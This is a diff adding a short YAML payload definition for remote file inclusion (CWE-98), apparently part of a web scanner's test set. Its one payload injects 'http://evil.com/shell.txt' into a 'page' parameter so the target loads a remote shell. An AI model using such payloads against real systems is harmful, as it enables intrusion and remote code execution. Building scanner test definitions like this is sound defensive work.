@@ -1,0 +1,14 @@
+name: "REMOTE_FILE_INCLUDE"
+description: >
+  Injects external shell URL.
+cwe: "Remote File Inclusion (CWE-98)"
+mitre_ttps:
+  - "T1190: Exploit Public-Facing Application"
+  - "T1105: Ingress Tool Transfer"
+request:
+  method: GET
+  param: page
+payloads:
+  - id: remote_file_include
+    payload: "http://evil.com/shell.txt"
+    description: Injects external shell URL.
